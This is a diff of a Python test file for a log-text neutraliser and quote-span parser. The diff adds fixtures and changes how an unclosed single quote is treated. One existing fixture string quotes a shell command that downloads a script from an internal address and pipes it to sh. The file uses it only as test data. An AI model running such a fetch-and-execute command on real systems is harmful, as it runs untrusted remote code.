@@ -238,6 +238,8 @@ JOINED = (
     ("No login was seen for the account whose key was read.", "No login was seen for the account."),
     ("No session was seen.The account ran curl.", "No session was seen."),
     ("No session was seen?it ran curl.", "No session was seen?"),
+    ("No login was seen for the account that ran sudo.", "No login was seen for the account."),
+    ("No session was seen from the host that sent the upload.", "No session was seen from that host."),
 )
 
 
@@ -282,12 +284,14 @@ def test_quoted_text_is_never_split_or_read_and_an_unclosed_quote_quotes_the_res
     command = "The shell ran `curl http://10.0.0.9/a.sh | sh; echo done. exit` as the web account."
     assert neutralise(f"{command} {SEEN}", limit=400).text == f"{command} {MARKER}"
     assert quoted_spans("a `b; c` d \"e. f\" g 'h; i' j") == [(2, 8), (11, 17), (20, 26)]
-    # an apostrophe in a word opens nothing; a single quote without a partner on its line opens nothing
+    # an apostrophe in a word opens nothing; a single quote without a partner on its line quotes the rest
     assert quoted_spans("the host's log and the users' files") == []
-    assert quoted_spans("it said 'done\nand left") == []
+    assert quoted_spans("it said 'done\nand left") == [(8, 22)]
     assert quoted_spans("it ran `id; no login was seen") == [(7, 29)]
     for text in ("It ran `id; no session was seen.", 'It printed "bye. No session was seen.',
-                 "It printed \u201cbye. No session was seen."):
+                 "It printed \u201cbye. No session was seen.", "The reply body was 'No such user. No session was seen.",
+                 "The reply body was \u2018No such user. No session was seen.",
+                 "It printed 'bye\nNo session was seen."):
         assert neutralise(text, limit=400).text is text
 
 
@@ -369,7 +373,7 @@ def test_the_check_reads_pathological_input_once(name):
 
 def test_an_unclosed_quote_is_paired_once_however_many_marks_follow():
     assert quoted_spans("\u201c" * 100_000) == [(0, 100_000)]
-    assert quoted_spans(" 'a" * 30_000) == [] and quoted_spans("`" * 7) == [(0, 2), (2, 4), (4, 6), (6, 7)]
+    assert quoted_spans(" 'a" * 30_000) == [(1, 90_000)] and quoted_spans("`" * 7) == [(0, 2), (2, 4), (4, 6), (6, 7)]
 
 
 def _second_event(repo, admission, event_id="ev2", argv=("whoami",)):
